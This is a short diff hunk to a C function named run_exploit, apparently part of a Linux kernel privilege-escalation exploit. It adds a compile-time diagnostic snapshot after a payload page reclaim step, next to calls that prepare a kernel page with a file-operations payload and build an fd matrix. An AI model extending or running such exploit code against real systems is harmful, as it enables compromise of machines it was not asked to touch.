@@ -1760,6 +1760,11 @@ int run_exploit(int argc, char **argv) {
 
   pin_to_core(CORE);
   page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
+#if defined(RMG_DIAG_RAW_PAYLOAD_SNAPSHOT) && \
+    RMG_DIAG_RAW_PAYLOAD_SNAPSHOT
+  if (page_base)
+    route_payload_snapshot("after-reclaim");
+#endif
 
   if (!prepare_route_craft()) {
     pr_warning("route craft fd matrix build failed\n");
